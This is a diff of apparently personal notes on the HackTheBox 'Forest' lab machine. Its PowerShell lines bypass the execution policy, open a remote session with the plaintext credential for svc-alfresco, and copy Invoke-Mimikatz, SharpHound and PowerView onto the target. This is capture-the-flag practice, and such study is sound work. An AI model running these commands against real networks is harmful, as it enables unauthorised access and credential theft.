@@ -51,3 +51,6 @@ Set-ExecutionPolicy -ExecutionPolicy Bypass -Scope Process -Force
   $target = "forest.htb.local";Set-Item WSMan:\localhost\Client\TrustedHosts -Value $target -Concatenate -Force; $pass = ConvertTo-SecureString 's3rvice' -AsPlainText -Force; $cred = New-Object System.Management.Automation.PSCredential('htb\svc-alfresco',$pass); $sess = New-PSSession -ComputerName $target -Credential $cred;
 
 
+>>>下載sharphound.ps1, Powerview.ps1, Invoke-Mimikatz.ps1
+  Copy-Item -ToSession $sess -Path .\Invoke-Mimikatz.ps1 -Destination C:\Users\svc-alfresco\Invoke-Mimikatz.ps1; Copy-Item -ToSession $sess -Path SharpHound.ps1 -Destination C:\Users\svc-alfresco\Sharphound.ps1; Copy-Item -ToSession $sess -Path .\PowerView.ps1 -Destination C:\Users\svc-alfresco\PowerView.ps1; Invoke-Command -Session $sess -ScriptBlock { Set-Location C:\Users\svc-alfresco; Get-ChildItem }
+
